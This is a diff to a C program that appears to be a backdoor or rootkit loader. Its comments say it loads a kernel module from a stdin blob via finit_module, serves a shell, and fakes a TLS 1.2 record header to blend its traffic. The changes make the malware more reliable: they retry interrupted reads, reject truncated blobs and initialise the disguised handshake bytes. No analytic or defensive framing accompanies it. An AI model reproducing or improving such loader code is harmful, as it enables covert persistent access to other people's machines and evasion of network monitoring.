@@ -156,8 +156,15 @@ static ssize_t read_all_fd(int fd, uint8_t *buf, size_t len)
     size_t off = 0;
     while (off < len) {
         ssize_t r = read(fd, buf + off, len - off);
-        if (r <= 0) return -1;
-        off += (size_t)r;
+        if (r > 0) {
+            off += (size_t)r;
+            continue;
+        }
+        if (r == 0)
+            return -1;      /* peer closed mid-frame */
+        if (errno == EINTR)
+            continue;
+        return -1;
     }
     return (ssize_t)off;
 }
@@ -183,14 +190,25 @@ static uint8_t *read_stdin_all(size_t *n)
     uint8_t *buf = malloc(cap);
     ssize_t r;
     if (!buf) return NULL;
-    while ((r = read(0, buf + len, cap - len)) > 0) {
-        len += (size_t)r;
-        if (len == cap) {
-            cap *= 2;
-            uint8_t *nb = realloc(buf, cap);
-            if (!nb) { free(buf); return NULL; }
-            buf = nb;
+    for (;;) {
+        r = read(0, buf + len, cap - len);
+        if (r > 0) {
+            len += (size_t)r;
+            if (len == cap) {
+                cap *= 2;
+                uint8_t *nb = realloc(buf, cap);
+                if (!nb) { free(buf); return NULL; }
+                buf = nb;
+            }
+            continue;
         }
+        if (r == 0)
+            break;              /* clean EOF */
+        if (errno == EINTR)
+            continue;           /* retry: a short read would truncate the blob */
+        fprintf(stderr, "stdin read: %s\n", strerror(errno));
+        free(buf);
+        return NULL;            /* real error: never pass a truncated blob on */
     }
     *n = len;
     return buf;
@@ -381,6 +399,15 @@ int main(void)
         close(mfd);
         if (rc < 0 && errno != EEXIST)
             _exit(1);
+    } else if (blob_len != 0) {
+        /* A 1..43-byte blob is a truncated stream: finit_module would be
+         * skipped and the caller would still record "module loaded". An
+         * EMPTY stdin is legitimate — the module is already loaded (insmod /
+         * initrd) and the loader only has to serve the shell. */
+        free(blob);
+        fprintf(stderr, "blob truncated (%zu bytes, need >= 44 or empty)\n",
+                blob_len);
+        _exit(1);
     } else {
         free(blob);
     }
@@ -433,6 +460,7 @@ int main(void)
     /* Traffic blending: first bytes look like a TLS 1.2 record. */
     {
         uint8_t hello[5 + 24];
+        memset(hello + 5, 0, 24);   /* defined bytes if urandom is unavailable */
         hello[0] = 0x16;
         hello[1] = 0x03; hello[2] = 0x01;
         hello[3] = 0x00; hello[4] = 24;
